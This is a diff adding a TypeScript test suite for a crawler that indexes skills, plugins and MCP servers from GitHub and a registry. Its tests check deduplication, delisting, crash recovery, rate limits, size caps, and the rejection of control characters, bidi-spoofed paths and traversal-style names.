@@ -1,0 +1,1122 @@
+import { describe, it, expect, beforeEach, afterAll } from "vitest";
+import { gzipSync } from "node:zlib";
+import tar from "tar-stream";
+import { fileDigest, skillDirectoryDigest } from "@harness-kit/core";
+import { MemoryIndexRepository } from "../src/memory.js";
+import { PostgresIndexRepository } from "../src/postgres.js";
+import { applyMigrations } from "../src/migrate.js";
+import type { IndexRepository } from "../src/repository.js";
+import type { PoolClient } from "pg";
+import { MemoryBlobStore } from "../src/blobs.js";
+import { crawl, type CrawlDeps } from "../src/crawl.js";
+import { licenseAllowsExcerpt } from "../src/licenses.js";
+import { packFiles } from "../src/crawl/pack.js";
+import { extractArchive, DEFAULT_CAPS, DEFAULT_REPO_BOUNDS } from "../src/archive.js";
+import { ArchiveTooLarge, RateLimited, type GitHubApi, type HeadResult, type RepoMeta } from "../src/github.js";
+
+const enc = new TextEncoder();
+
+type FakeRepo = {
+  commit: string;
+  files: Record<string, string>;
+  meta?: Partial<RepoMeta>;
+  gone?: boolean;
+  tooLarge?: boolean;
+  hang?: boolean;
+  /** Symlink entries: path → target. */
+  links?: Record<string, string>;
+};
+
+async function buildTar(files: Record<string, string>, links: Record<string, string>, prefix: string): Promise<Uint8Array> {
+  const pack = tar.pack();
+  const chunks: Buffer[] = [];
+  pack.on("data", (c) => chunks.push(c as Buffer));
+  const done = new Promise<void>((resolve) => pack.on("end", () => resolve()));
+  for (const [path, text] of Object.entries(files)) {
+    const body = Buffer.from(text);
+    await new Promise<void>((res, rej) => pack.entry({ name: `${prefix}/${path}`, size: body.length }, body, (e) => (e ? rej(e) : res())));
+  }
+  for (const [path, target] of Object.entries(links)) {
+    await new Promise<void>((res, rej) =>
+      pack.entry({ name: `${prefix}/${path}`, type: "symlink", linkname: target, size: 0 }, (e) => (e ? rej(e) : res())),
+    );
+  }
+  pack.finalize();
+  await done;
+  return new Uint8Array(gzipSync(Buffer.concat(chunks)));
+}
+
+class FakeGitHub implements GitHubApi {
+  calls: string[] = [];
+  /** Calls allowed before RateLimited is thrown. */
+  limit = Infinity;
+  search = new Map<string, string[][]>();
+  constructor(public repos: Record<string, FakeRepo>) {}
+
+  #call(what: string): void {
+    if (this.calls.length >= this.limit) throw new RateLimited(new Date(0).toISOString());
+    this.calls.push(what);
+  }
+
+  #get(repo: string): FakeRepo | undefined {
+    const key = Object.keys(this.repos).find((k) => k.toLowerCase() === repo.toLowerCase());
+    return key ? this.repos[key] : undefined;
+  }
+
+  async headCommit(repo: string, etag?: string): Promise<HeadResult> {
+    this.#call(`head ${repo}`);
+    const r = this.#get(repo);
+    if (!r || r.gone) return { status: "gone" };
+    const tag = `"${r.commit}"`;
+    return etag === tag ? { status: "unchanged" } : { status: "changed", commit: r.commit, etag: tag };
+  }
+
+  async repoMeta(repo: string): Promise<RepoMeta> {
+    this.#call(`meta ${repo}`);
+    const r = this.#get(repo)!;
+    return { stars: 3, license: "MIT", pushedAt: "2026-11-01T00:00:00.000Z", createdAt: "2025-01-01T00:00:00.000Z", fork: false, ...r.meta };
+  }
+
+  async archive(repo: string, commit: string, signal?: AbortSignal): Promise<Uint8Array> {
+    this.#call(`archive ${repo}`);
+    const r = this.#get(repo)!;
+    if (r.tooLarge) throw new ArchiveTooLarge(16);
+    if (r.hang) {
+      return new Promise((_, reject) => signal?.addEventListener("abort", () => reject(signal.reason)));
+    }
+    if (r.links) return buildTar(r.files, r.links, `${repo.replace("/", "-")}-${commit}`);
+    const files = Object.entries(r.files).map(([path, text]) => ({ path, bytes: enc.encode(text) }));
+    return packFiles(files, `${repo.replace("/", "-")}-${commit}`);
+  }
+
+  async hasFile(repo: string, _commit: string, path: string): Promise<boolean> {
+    this.#call(`file ${repo} ${path}`);
+    const r = this.#get(repo)!;
+    return path in r.files || path in (r.links ?? {});
+  }
+
+  async searchCode(query: string, page: number): Promise<string[]> {
+    this.#call(`search ${query} ${page}`);
+    return this.search.get(query)?.[page - 1] ?? [];
+  }
+
+  callsUsed(): number {
+    return this.calls.length;
+  }
+}
+
+function mcpFetch(pages: Array<{ servers: unknown[]; next?: string }>): typeof fetch {
+  return (async (input: string | URL | Request) => {
+    const url = new URL(String(input));
+    const cursor = url.searchParams.get("cursor");
+    const index = cursor ? Number(cursor) : 0;
+    const page = pages[index] ?? { servers: [] };
+    return new Response(JSON.stringify({ servers: page.servers, metadata: page.next ? { nextCursor: page.next } : {} }), {
+      headers: { "content-type": "application/json" },
+    });
+  }) as typeof fetch;
+}
+
+const skill = (name: string, description: string, body = "Body text.") =>
+  `---\nname: ${name}\ndescription: ${description}\n---\n${body}\n`;
+
+/** Assertions read through `repo` (full access); the crawl writes through `crawlRepo`, which on Postgres runs as index_crawler. */
+let repo: IndexRepository;
+let crawlRepo: IndexRepository;
+let blobs: MemoryBlobStore;
+let clock: number;
+
+// The whole crawl suite runs against memory, and against Postgres when INDEX_TEST_DATABASE_URL is set.
+const databaseUrl = process.env.INDEX_TEST_DATABASE_URL;
+let pg: PostgresIndexRepository | undefined;
+let crawlerClient: PoolClient | undefined;
+const harnesses: Array<{ name: string; setup: () => Promise<{ repo: IndexRepository; crawlRepo: IndexRepository }> }> = [
+  {
+    name: "memory",
+    setup: async () => {
+      const m = new MemoryIndexRepository();
+      return { repo: m, crawlRepo: m };
+    },
+  },
+];
+if (databaseUrl) {
+  harnesses.push({
+    name: "postgres",
+    async setup() {
+      pg ??= PostgresIndexRepository.fromConnectionString(databaseUrl);
+      await applyMigrations(pg.pool);
+      await pg.pool.query("TRUNCATE items, versions, scans, scan_queue, events, blocklist, crawl_state, flags RESTART IDENTITY CASCADE");
+      await pg.pool.query("UPDATE event_counter SET n = 0");
+      if (!crawlerClient) {
+        crawlerClient = await pg.pool.connect();
+        await crawlerClient.query("SET ROLE index_crawler");
+      }
+      return { repo: pg, crawlRepo: pg.onClient(crawlerClient) };
+    },
+  });
+}
+afterAll(async () => {
+  crawlerClient?.release();
+  await pg?.pool.end();
+});
+
+function deps(github: FakeGitHub, extra: Partial<CrawlDeps> = {}): CrawlDeps {
+  return {
+    repo: crawlRepo,
+    github,
+    blobs,
+    fetch: mcpFetch([]),
+    now: () => new Date(clock),
+    deadlineMs: 3_600_000,
+    seeds: Object.keys(github.repos),
+    searchQueries: [],
+    ...extra,
+  };
+}
+
+async function events() {
+  return repo.eventsSince(0, 1000);
+}
+
+const PDF = { "skills/pdf/SKILL.md": skill("pdf", "Reads PDFs") };
+
+describe.each(harnesses)("crawl ($name)", (harness) => {
+  beforeEach(async () => {
+    ({ repo, crawlRepo } = await harness.setup());
+    blobs = new MemoryBlobStore();
+    clock = Date.parse("2026-12-01T00:00:00.000Z");
+  });
+
+  it("paused flag stops before any call", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await repo.setFlag("crawlPaused", true);
+    let fetched = 0;
+    const report = await crawl(deps(gh, { fetch: (async () => (fetched++, new Response("{}"))) as typeof fetch }));
+    expect(report.stoppedEarly).toBe("paused");
+    expect(report.githubCalls).toBe(0);
+    expect(gh.calls).toEqual([]);
+    expect(fetched).toBe(0);
+  });
+
+  it("unchanged repo costs one call", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    gh.calls = [];
+    const report = await crawl(deps(gh));
+    expect(gh.calls).toEqual(["head o/a"]);
+    expect(report).toMatchObject({ reposChecked: 1, reposChanged: 0, versionsAdded: 0, githubCalls: 1 });
+  });
+
+  it("dedupes repos case-insensitively", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh, { seeds: ["O/A", "o/a"] }));
+    expect(gh.calls.filter((c) => c.startsWith("head"))).toHaveLength(1);
+  });
+
+  it("new item emits new-item and enqueues a scan with the archive in blobs", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: { ...PDF, "README.md": "repo readme" } } });
+    const report = await crawl(deps(gh));
+    const id = "gh:o/a/skills/pdf";
+    const item = await repo.getItem(id);
+    expect(item).toMatchObject({ id, kind: "skill", name: "pdf", description: "Reads PDFs", repo: "o/a", path: "skills/pdf", status: "active", license: "MIT", stars: 3 });
+    expect(item!.sources).toEqual([id]);
+
+    const bytes = enc.encode(PDF["skills/pdf/SKILL.md"]);
+    const digest = skillDirectoryDigest([{ path: "SKILL.md", digest: fileDigest(bytes) }]);
+    const v = await repo.latestVersion(id);
+    expect(v).toMatchObject({ itemId: id, digest, installedDigest: digest, commit: "c1", files: 1 });
+
+    expect(await events()).toEqual([expect.objectContaining({ type: "new-item", itemId: id, digest })]);
+
+    const job = await repo.claimScan();
+    expect(job).toEqual({ itemId: id, digest, archiveKey: `archives/${digest}.tgz`, attempts: 1 });
+    const tgz = await blobs.get(job!.archiveKey);
+    expect(tgz).not.toBeNull();
+    const extracted = await extractArchive(tgz!, DEFAULT_CAPS);
+    expect(extracted.ok && extracted.files.map((f) => f.path)).toEqual(["SKILL.md"]);
+    expect(report).toMatchObject({ reposChecked: 1, reposChanged: 1, versionsAdded: 1 });
+  });
+
+  it("README-only change adds a version but no new-version event", async () => {
+    const files = { ...PDF, "skills/pdf/README.md": "v1", "skills/pdf/.github/x.yml": "a" };
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files } });
+    await crawl(deps(gh));
+    const id = "gh:o/a/skills/pdf";
+    const v1 = (await repo.latestVersion(id))!;
+
+    gh.repos["o/a"] = { commit: "c2", files: { ...files, "skills/pdf/README.md": "v2", "skills/pdf/CHANGELOG.md": "new", "skills/pdf/.github/x.yml": "b" } };
+    const report = await crawl(deps(gh));
+    const v2 = (await repo.latestVersion(id))!;
+    expect(v2.digest).not.toBe(v1.digest);
+    expect(v2.installedDigest).toBe(v1.installedDigest);
+    expect(v2).toMatchObject({ commit: "c2", files: 4 });
+    expect(report.versionsAdded).toBe(1);
+    expect((await events()).map((e) => e.type)).toEqual(["new-item"]);
+
+    gh.repos["o/a"] = { commit: "c3", files: { ...files, "skills/pdf/SKILL.md": skill("pdf", "Reads PDFs", "Changed.") } };
+    await crawl(deps(gh));
+    const v3 = (await repo.latestVersion(id))!;
+    expect((await events()).map((e) => e.type)).toEqual(["new-item", "new-version"]);
+    expect((await events())[1]).toMatchObject({ itemId: id, digest: v3.digest });
+  });
+
+  it("identical tree in two repos is one item with two sources, with the older firstSeen primary", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    clock += 86_400_000;
+    gh.repos["p/b"] = { commit: "d1", files: { "tools/pdf/SKILL.md": PDF["skills/pdf/SKILL.md"] } };
+    await crawl(deps(gh, { seeds: ["p/b", "o/a"] }));
+
+    expect(await repo.getItem("gh:p/b/tools/pdf")).toBeNull();
+    const item = (await repo.getItem("gh:o/a/skills/pdf"))!;
+    expect(item.sources).toEqual(["gh:o/a/skills/pdf", "gh:p/b/tools/pdf"]);
+    expect(item.repo).toBe("o/a");
+    expect(item.firstSeen).toBe("2026-12-01T00:00:00.000Z");
+    expect((await events()).map((e) => e.type)).toEqual(["new-item"]);
+  });
+
+  it("fork with identical tree adds a source, not an item", async () => {
+    const gh = new FakeGitHub({
+      "o/a": { commit: "c1", files: PDF },
+      "f/a": { commit: "c1", files: PDF, meta: { fork: true, parent: "o/a" } },
+      "g/a": { commit: "c9", files: { "skills/pdf/SKILL.md": skill("pdf", "Reads PDFs better") }, meta: { fork: true, parent: "o/a" } },
+    });
+    await crawl(deps(gh));
+    expect(await repo.getItem("gh:f/a/skills/pdf")).toBeNull();
+    expect((await repo.getItem("gh:o/a/skills/pdf"))!.sources).toEqual(["gh:o/a/skills/pdf", "gh:f/a/skills/pdf"]);
+    // A fork whose tree differs is its own item.
+    expect(await repo.getItem("gh:g/a/skills/pdf")).toMatchObject({ status: "active", description: "Reads PDFs better" });
+  });
+
+  it("a source whose tree diverges leaves the shared item and becomes its own", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF }, "f/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    gh.repos["f/a"] = { commit: "c2", files: { "skills/pdf/SKILL.md": skill("pdf", "Forked") } };
+    await crawl(deps(gh));
+    expect((await repo.getItem("gh:o/a/skills/pdf"))!.sources).toEqual(["gh:o/a/skills/pdf"]);
+    expect(await repo.getItem("gh:f/a/skills/pdf")).toMatchObject({ description: "Forked", sources: ["gh:f/a/skills/pdf"] });
+  });
+
+  it("a primary going missing releases its copies, which become their own items", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF }, "f/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    gh.repos["o/a"].gone = true;
+    // f/a comes first, so it is already checked (unchanged) when o/a goes missing.
+    await crawl(deps(gh, { seeds: ["f/a", "o/a"] }));
+    expect(await repo.getItem("gh:o/a/skills/pdf")).toMatchObject({ status: "missing" });
+    expect(await repo.getItem("gh:f/a/skills/pdf")).toBeNull();
+    // f/a is unchanged, but its etag was cleared, so the next run re-processes it.
+    gh.calls = [];
+    await crawl(deps(gh, { seeds: ["f/a", "o/a"] }));
+    expect(gh.calls).toContain("archive f/a");
+    expect(await repo.getItem("gh:f/a/skills/pdf")).toMatchObject({ status: "active", sources: ["gh:f/a/skills/pdf"] });
+    expect((await repo.getItem("gh:o/a/skills/pdf"))!.sources).toEqual(["gh:o/a/skills/pdf"]);
+  });
+
+  it("a primary's noindex does not delist its copies", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF }, "f/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    gh.repos["o/a"] = { commit: "c2", files: { ...PDF, ".harness-noindex": "" } };
+    await crawl(deps(gh));
+    await crawl(deps(gh));
+    expect(await repo.getItem("gh:o/a/skills/pdf")).toMatchObject({ status: "delisted" });
+    expect(await repo.getItem("gh:f/a/skills/pdf")).toMatchObject({ status: "active" });
+    expect((await events()).filter((e) => e.type === "delisted").map((e) => e.itemId)).toEqual(["gh:o/a/skills/pdf"]);
+  });
+
+  it("records the listing marketplace as a source", async () => {
+    const market = JSON.stringify({ name: "m", plugins: [{ name: "q", source: { source: "github", repo: "p/q" } }] });
+    const gh = new FakeGitHub({
+      "o/m": { commit: "m1", files: { ".claude-plugin/marketplace.json": market } },
+      "p/q": { commit: "q1", files: { "SKILL.md": skill("q", "Q") } },
+    });
+    await crawl(deps(gh, { seeds: ["o/m"] }));
+    expect((await repo.getItem("gh:p/q"))!.sources).toEqual(["gh:p/q", "listed-by:gh:o/m"]);
+
+    // A second marketplace listing an already indexed, unchanged repo is applied on the next pass.
+    gh.repos["r/n"] = { commit: "n1", files: { ".claude-plugin/marketplace.json": market } };
+    await crawl(deps(gh, { seeds: ["o/m", "r/n"] }));
+    expect((await repo.getItem("gh:p/q"))!.sources).toEqual(["gh:p/q", "listed-by:gh:o/m", "listed-by:gh:r/n"]);
+  });
+
+  it("a crash mid-write still emits each event and scans each version on the next run", async () => {
+    const real = repo;
+    const crashOn = (method: "addVersion" | "appendEvent" | "enqueueScan") => {
+      let armed = true;
+      return new Proxy(crawlRepo, {
+        get(target, prop, receiver) {
+          const value = Reflect.get(target, prop, receiver);
+          if (prop === method && armed) {
+            return async (...args: unknown[]) => {
+              if ((args[0] as { type?: string }).type === "missing") return (value as Function).apply(target, args);
+              armed = false;
+              throw new Error("crash");
+            };
+          }
+          return typeof value === "function" ? value.bind(target) : value;
+        },
+      });
+    };
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    const id = "gh:o/a/skills/pdf";
+
+    // Crash after the item row is written, before its version.
+    expect((await crawl(deps(gh, { repo: crashOn("addVersion") }))).skipped["error:db"]).toBe(1);
+    expect(await real.getItem(id)).not.toBeNull();
+    await crawl(deps(gh));
+    expect((await events()).map((e) => e.type)).toEqual(["new-item"]);
+    expect(await real.latestVersion(id)).toMatchObject({ commit: "c1" });
+    expect((await real.claimScan())?.itemId).toBe(id);
+
+    // Crash after a changed version is written, before its new-version event.
+    gh.repos["o/a"] = { commit: "c2", files: { "skills/pdf/SKILL.md": skill("pdf", "Reads PDFs", "v2") } };
+    expect((await crawl(deps(gh, { repo: crashOn("appendEvent") }))).skipped["error:db"]).toBe(1);
+    expect(await real.latestVersion(id)).toMatchObject({ commit: "c2" });
+    await crawl(deps(gh));
+    expect((await events()).map((e) => e.type)).toEqual(["new-item", "new-version"]);
+    expect((await real.claimScan())?.itemId).toBe(id);
+
+    // Crash while queueing the scan: no version may exist without a scan job.
+    gh.repos["o/a"] = { commit: "c3", files: { "skills/pdf/SKILL.md": skill("pdf", "Reads PDFs", "v3") } };
+    expect((await crawl(deps(gh, { repo: crashOn("enqueueScan") }))).skipped["error:db"]).toBe(1);
+    await crawl(deps(gh));
+    const v3 = (await real.latestVersion(id))!;
+    expect(v3).toMatchObject({ commit: "c3" });
+    expect(await real.claimScan()).toMatchObject({ itemId: id, digest: v3.digest });
+  });
+
+  it("NUL and control characters in untrusted strings are stripped, and one bad repo never stalls the crawl", async () => {
+    const market = JSON.stringify({
+      name: "m",
+      plugins: [{ name: "plu\u0000gin\u0007", description: "de\u0000sc\r\nline two\tok", source: "./plugins/p" }],
+    });
+    const gh = new FakeGitHub({
+      "o/nul": {
+        commit: "c1",
+        files: {
+          ".claude-plugin/marketplace.json": market,
+          "plugins/p/.claude-plugin/plugin.json": "{}",
+          "plugins/p/README.md": "read\u0000me\u0001 body",
+          "skills/s/SKILL.md": '---\nname: "sk\\0ill"\ndescription: "a\\0b"\n---\nbo\u0000dy\n',
+        },
+      },
+      "o/after": { commit: "c1", files: { "SKILL.md": skill("after", "After") } },
+    });
+    const fetch = mcpFetch([{ servers: [{ server: { name: "io.n/u\u0000l", description: "m\u0000cp" } }] }]);
+    const report = await crawl(deps(gh, { fetch }));
+    expect(report.skipped["error:db"]).toBeUndefined();
+    expect(await repo.getItem("gh:o/nul/plugins/p")).toMatchObject({ name: "plugin", description: "desc\nline two\tok", excerpt: "readme body" });
+    expect(await repo.getItem("gh:o/nul/skills/s")).toMatchObject({ name: "skill", description: "ab", excerpt: "body" });
+    expect(await repo.getItem("gh:o/after")).not.toBeNull();
+    expect(await repo.getItem("mcp:io.n/ul")).toMatchObject({ name: "io.n/ul", description: "mcp" });
+  });
+
+  it("a repo whose writes fail is counted and retried, and the crawl moves on", async () => {
+    const real = repo;
+    let failing = true;
+    const flaky = new Proxy(crawlRepo, {
+      get(target, prop, receiver) {
+        const value = Reflect.get(target, prop, receiver);
+        if (prop === "upsertItem") {
+          return async (item: { id: string }) => {
+            if (failing && item.id.startsWith("gh:o/bad")) throw new Error("22021");
+            return (value as Function).call(target, item);
+          };
+        }
+        return typeof value === "function" ? value.bind(target) : value;
+      },
+    });
+    const gh = new FakeGitHub({
+      "o/bad": { commit: "c1", files: { "skills/pdf/SKILL.md": skill("pdf", "Other") } },
+      "o/good": { commit: "c1", files: PDF },
+    });
+    const report = await crawl(deps(gh, { repo: flaky }));
+    expect(report.stoppedEarly).toBeUndefined();
+    expect(report.skipped["error:db"]).toBe(1);
+    expect(await real.getItem("gh:o/good/skills/pdf")).not.toBeNull();
+    // The failed repo's etag was not advanced: the next run fetches it again.
+    failing = false;
+    gh.calls = [];
+    await crawl(deps(gh, { repo: flaky }));
+    expect(gh.calls).toContain("archive o/bad");
+    expect(await real.getItem("gh:o/bad/skills/pdf")).not.toBeNull();
+
+    // The same holds for MCP Registry entries.
+    failing = true;
+    const fetch = mcpFetch([{ servers: [{ server: { name: "io.a/one", description: "1" } }, { server: { name: "io.a/two", description: "2" } }] }]);
+    const flakyMcp = new Proxy(crawlRepo, {
+      get(target, prop, receiver) {
+        const value = Reflect.get(target, prop, receiver);
+        if (prop === "upsertItem") {
+          return async (item: { id: string }) => {
+            if (failing && item.id === "mcp:io.a/one") throw new Error("22021");
+            return (value as Function).call(target, item);
+          };
+        }
+        return typeof value === "function" ? value.bind(target) : value;
+      },
+    });
+    const mcpReport = await crawl(deps(new FakeGitHub({}), { repo: flakyMcp, fetch }));
+    expect(mcpReport.skipped["error:db"]).toBe(1);
+    expect(await real.getItem("mcp:io.a/two")).not.toBeNull();
+  });
+
+  it("indexes paths with spaces and Unicode; an id over 500 characters is not stored", async () => {
+    const longDir = ["a", "b", "c"].map((c) => c.repeat(170)).join("/");
+    const gh = new FakeGitHub({
+      "o/a": {
+        commit: "c1",
+        files: {
+          "skills/My Tool/SKILL.md": skill("my-tool", "Spaced"),
+          "skills/工具/SKILL.md": skill("gongju", "Unicode"),
+          [`${longDir}/SKILL.md`]: skill("long", "Long"),
+        },
+      },
+    });
+    await crawl(deps(gh));
+    expect(await repo.latestVersion("gh:o/a/skills/My Tool")).toMatchObject({ commit: "c1" });
+    expect(await repo.latestVersion("gh:o/a/skills/工具")).toMatchObject({ commit: "c1" });
+    const longId = `gh:o/a/${longDir}`;
+    expect(longId.length).toBeGreaterThan(500);
+    expect(await repo.getItem(longId)).toBeNull();
+    expect(await repo.latestVersion(longId)).toBeNull();
+  });
+
+  it("stores no row for a path holding a bidi control, and counts it", async () => {
+    const spoof = "skills/\u202Etxt.exe";
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: { ...PDF, [`${spoof}/SKILL.md`]: skill("spoof", "Spoof") } } });
+    const report = await crawl(deps(gh));
+    expect(report.skipped["unsupported-path"]).toBe(1);
+    expect(await repo.getItem(`gh:o/a/${spoof}`)).toBeNull();
+    expect(await repo.getItem("gh:o/a/skills/pdf")).toMatchObject({ status: "active" });
+  });
+
+  it("stores no row for an MCP name that is not a valid item id", async () => {
+    const fetch = mcpFetch([{ servers: [{ server: { name: "io.a/../x", description: "bad" } }, { server: { name: "io.a/ok", description: "ok" } }] }]);
+    const report = await crawl(deps(new FakeGitHub({}), { fetch }));
+    expect(report.skipped["unsupported-id"]).toBe(1);
+    expect(await repo.getItem("mcp:io.a/../x")).toBeNull();
+    expect(await repo.getItem("mcp:io.a/ok")).not.toBeNull();
+  });
+
+  it("noindex delists with an event", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    gh.repos["o/a"] = { commit: "c2", files: { ...PDF, ".harness-noindex": "" } };
+    await crawl(deps(gh));
+    const id = "gh:o/a/skills/pdf";
+    expect(await repo.getItem(id)).toMatchObject({ status: "delisted", delistReason: "noindex" });
+    expect((await events()).map((e) => [e.type, e.reason])).toEqual([["new-item", undefined], ["delisted", "noindex"]]);
+    // No new version is recorded for an opted-out commit.
+    expect((await repo.latestVersion(id))!.commit).toBe("c1");
+
+    gh.repos["o/a"] = { commit: "c3", files: { ...PDF, ".harness-noindex": "x" } };
+    await crawl(deps(gh));
+    expect(await events()).toHaveLength(2);
+  });
+
+  it("a repo with noindex from the start creates nothing", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: { ...PDF, ".harness-noindex": "" } } });
+    await crawl(deps(gh));
+    expect(await repo.getItem("gh:o/a/skills/pdf")).toBeNull();
+    expect(await events()).toEqual([]);
+  });
+
+  it("gone repo marks items missing, keeps versions, one missing event", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    const id = "gh:o/a/skills/pdf";
+    const v = await repo.latestVersion(id);
+    gh.repos["o/a"].gone = true;
+    await crawl(deps(gh));
+    await crawl(deps(gh));
+    expect(await repo.getItem(id)).toMatchObject({ status: "missing" });
+    expect(await repo.latestVersion(id)).toEqual(v);
+    expect((await events()).map((e) => e.type)).toEqual(["new-item", "missing"]);
+
+    // Coming back revives the item without a new-item event.
+    gh.repos["o/a"] = { commit: "c1", files: PDF };
+    await crawl(deps(gh));
+    expect(await repo.getItem(id)).toMatchObject({ status: "active" });
+    expect((await events()).map((e) => e.type)).toEqual(["new-item", "missing"]);
+  });
+
+  it("an item removed from a changed repo is marked missing", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: { ...PDF, "skills/csv/SKILL.md": skill("csv", "CSV") } } });
+    await crawl(deps(gh));
+    gh.repos["o/a"] = { commit: "c2", files: PDF };
+    await crawl(deps(gh));
+    expect(await repo.getItem("gh:o/a/skills/csv")).toMatchObject({ status: "missing" });
+    expect(await repo.getItem("gh:o/a/skills/pdf")).toMatchObject({ status: "active" });
+  });
+
+  it("rate limit mid-crawl saves cursor and writes no partial version", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF }, "o/b": { commit: "b1", files: { "SKILL.md": skill("b", "B") } } });
+    gh.limit = 4; // head, meta, archive for o/a; head for o/b; meta for o/b throws
+    const report = await crawl(deps(gh));
+    expect(report.stoppedEarly).toBe("rate-limit");
+    expect(await repo.getItem("gh:o/a/skills/pdf")).not.toBeNull();
+    expect(await repo.getItem("gh:o/b")).toBeNull();
+    expect(await repo.latestVersion("gh:o/b")).toBeNull();
+    expect((await events()).map((e) => e.itemId)).toEqual(["gh:o/a/skills/pdf"]);
+    expect((await repo.getCrawlState("crawl:position"))?.cursor).toBe("o/b");
+
+    gh.limit = Infinity;
+    gh.calls = [];
+    const next = await crawl(deps(gh));
+    expect(next.stoppedEarly).toBeUndefined();
+    expect(gh.calls[0]).toBe("head o/b");
+    expect(await repo.getItem("gh:o/b")).toMatchObject({ name: "b" });
+    expect((await repo.getCrawlState("crawl:position"))?.cursor).toBeUndefined();
+  });
+
+  it("rate limit still runs the MCP registry, which uses no GitHub budget", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    gh.limit = 0;
+    const report = await crawl(deps(gh, { fetch: mcpFetch([{ servers: [{ server: { name: "io.x/y", description: "Y" } }] }]) }));
+    expect(report.stoppedEarly).toBe("rate-limit");
+    expect(report.githubCalls).toBe(0);
+    expect(await repo.getItem("mcp:io.x/y")).toMatchObject({ kind: "mcp-server", status: "active" });
+  });
+
+  it("deadline stops the crawl and saves the position", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF }, "o/b": { commit: "b1", files: { "SKILL.md": skill("b", "B") } } });
+    const start = clock;
+    const report = await crawl(deps(gh, { now: () => new Date((clock += 600)), deadlineMs: 1000 }));
+    expect(report.stoppedEarly).toBe("deadline");
+    expect(gh.calls.some((c) => c.includes("o/b"))).toBe(false);
+    expect((await repo.getCrawlState("crawl:position"))?.cursor).toBe("o/b");
+    expect(clock).toBeGreaterThan(start);
+  });
+
+  it("cap breach records skipped with the cap name", async () => {
+    const gh = new FakeGitHub({
+      "o/a": { commit: "c1", files: PDF },
+      "o/big": { commit: "x1", files: {}, tooLarge: true },
+    });
+    const first = await crawl(deps(gh));
+    expect(first.skipped).toEqual({ "cap:archive": 1 });
+    expect(await repo.getItem("gh:o/big")).toBeNull();
+    const id = "gh:o/a/skills/pdf";
+    const good = (await repo.latestVersion(id))!;
+
+    gh.repos["o/a"] = { commit: "c2", files: { ...PDF, "skills/pdf/a.md": "a", "skills/pdf/b.md": "b" } };
+    gh.repos["o/z"] = { commit: "z1", files: { "SKILL.md": skill("z", "Z") } };
+    const report = await crawl(deps(gh, { caps: { ...DEFAULT_CAPS, maxFiles: 2 } }));
+    // No version for the breached commit; the reason is on the item.
+    expect(await repo.latestVersion(id)).toEqual(good);
+    expect((await repo.getItem(id))!.lastSkip).toEqual({ reason: "cap:maxFiles", commit: "c2", at: expect.any(String) });
+    expect(report).toMatchObject({ versionsAdded: 1, skipped: { "cap:maxFiles": 1 } });
+    // The crawl continued past the breach.
+    expect(await repo.getItem("gh:o/z")).not.toBeNull();
+    // No scan or event for a skipped commit.
+    expect((await events()).map((e) => e.type)).toEqual(["new-item", "new-item"]);
+    expect((await repo.claimScan())!.itemId).toBe(id);
+    expect((await repo.claimScan())!.itemId).toBe("gh:o/z");
+    expect(await repo.claimScan()).toBeNull();
+
+    // The next good commit compares against the last good version, not the skip.
+    gh.repos["o/a"] = { commit: "c3", files: { ...PDF, "skills/pdf/README.md": "docs" } };
+    await crawl(deps(gh));
+    const after = (await repo.latestVersion(id))!;
+    expect(after).toMatchObject({ commit: "c3", installedDigest: good.installedDigest });
+    // A good crawl clears the skip.
+    expect((await repo.getItem(id))!.lastSkip).toBeUndefined();
+    expect((await events()).map((e) => e.type)).toEqual(["new-item", "new-item"]);
+  });
+
+  it("per-item wall-clock breach records cap:timeout and continues", async () => {
+    const gh = new FakeGitHub({
+      "o/a": { commit: "c1", files: PDF },
+      "o/z": { commit: "z1", files: { "SKILL.md": skill("z", "Z") } },
+    });
+    await crawl(deps(gh));
+    gh.repos["o/a"] = { commit: "c2", files: PDF, hang: true };
+    gh.repos["o/z"] = { commit: "z2", files: { "SKILL.md": skill("z", "Z2") } };
+    const report = await crawl(deps(gh, { itemTimeoutMs: 30 }));
+    expect(report.skipped["cap:timeout"]).toBe(1);
+    // Nothing durable for a transient breach.
+    const good = (await repo.latestVersion("gh:o/a/skills/pdf"))!;
+    expect(good).toMatchObject({ commit: "c1" });
+    expect((await repo.getItem("gh:o/a/skills/pdf"))!.lastSkip).toBeUndefined();
+    expect(await repo.getItem("gh:o/z")).toMatchObject({ description: "Z2" });
+
+    // A timeout keeps the old etag: the next run retries the same commit.
+    gh.repos["o/a"] = { commit: "c2", files: PDF };
+    gh.calls = [];
+    await crawl(deps(gh));
+    expect(gh.calls).toContain("archive o/a");
+    // Unchanged digest: latest is still the good version.
+    expect(await repo.latestVersion("gh:o/a/skills/pdf")).toEqual(good);
+  });
+
+  it("per-item caps apply per item: a deep file in an unrelated folder skips nothing", async () => {
+    const gh = new FakeGitHub({ "o/a": { commit: "c1", files: PDF } });
+    await crawl(deps(gh));
+    gh.repos["o/a"] = {
+      commit: "c2",
